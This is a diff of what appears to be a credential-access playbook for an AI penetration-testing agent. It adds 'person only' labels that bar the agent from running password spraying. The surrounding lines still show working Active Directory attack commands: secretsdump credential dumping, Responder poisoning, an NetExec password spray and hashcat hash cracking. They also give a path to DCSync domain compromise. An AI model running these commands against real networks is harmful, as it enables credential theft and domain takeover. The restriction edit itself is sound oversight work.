@@ -27,6 +27,7 @@ secretsdump.py '<DOMAIN>/<USER>:<PASS>@<TARGET>' -outputfile secretsdump_<TARGET
 # Responder LLMNR/NBT-NS poisoning
 responder -I eth0 -dwPv | tee responder_<TARGET>.log
 
+# PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
 # Password spray with NetExec
 nxc smb <TARGET> -u users.txt -p 'Spring2026!' --continue-on-success | tee spray_<TARGET>.log
 
@@ -42,7 +43,7 @@ hashcat -m 1000 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/h
 | T1003.002 | OS Credential Dumping: SAM | reg save, secretsdump.py |
 | T1003.004 | OS Credential Dumping: LSA Secrets | secretsdump.py, Mimikatz |
 | T1557.001 | LLMNR/NBT-NS Poisoning | Responder |
-| T1110.003 | Password Spraying | CrackMapExec, NetExec, DomainPasswordSpray |
+| T1110.003 | Password Spraying (person only) | CrackMapExec, NetExec, DomainPasswordSpray |
 | T1187 | Forced Authentication | ntlmrelayx.py, PetitPotam |
 
 ## 1. LSASS Memory Dumping
@@ -216,6 +217,8 @@ nxc ldap <DC_IP> -u '<USER>' -p '<PASS>' -M ldap-checker
 
 ## 6. Password Spraying
 
+PERSON ONLY: this step is done by a person, and only where the engagement's rules explicitly allow it. The agent never runs it.
+
 ### CrackMapExec / NetExec
 ```bash
 # Spray single password across user list (SMB)
@@ -301,8 +304,8 @@ hashcat -m 1000 hashes.txt --show
 | Responder | LLMNR/NBT-NS/mDNS poisoning | `-I eth0 -dwPv` |
 | ntlmrelayx.py | NTLM relay to SMB/LDAP/HTTP | `-t`, `-tf`, `-socks`, `--adcs` |
 | PetitPotam | NTLM auth coercion via MS-EFSRPC | Target IP + listener IP |
-| NetExec (nxc) | Password spray, enum, relay-list | `--pass-pol`, `--gen-relay-list` |
-| DomainPasswordSpray | AD-native PowerShell spraying | `-Password`, `-UserList` |
+| NetExec (nxc) | Password spray (person only), enum, relay-list | `--pass-pol`, `--gen-relay-list` |
+| DomainPasswordSpray | AD-native PowerShell spraying (person only) | `-Password`, `-UserList` |
 | Hashcat | GPU-accelerated hash cracking | `-m`, `-r`, `-a 3` (mask) |
 | pypykatz | Python Mimikatz (parse dumps offline) | `lsa minidump <file>` |
 
@@ -350,8 +353,8 @@ Credential Access ─┬─► Lateral Movement
 - **Valid plaintext/NTLM hash** → Pass-the-Hash via CrackMapExec/Impacket → Lateral Movement skill
 - **Kerberos tickets** → Pass-the-Ticket via Rubeus → Lateral Movement skill
 - **Domain Admin hash** → DCSync for full domain compromise → Lateral Movement skill
-- **Local admin hash** → Spray across hosts for reuse → Lateral Movement skill
-- **Cracked password** → Re-spray for password reuse → additional Credential Access
+- **Local admin hash** → Spray across hosts for reuse (person only) → Lateral Movement skill
+- **Cracked password** → Re-spray for password reuse (person only) → additional Credential Access
 - **Service account creds** → Check for privilege escalation paths → Privilege Escalation skill
 
 ## Bundled Resources
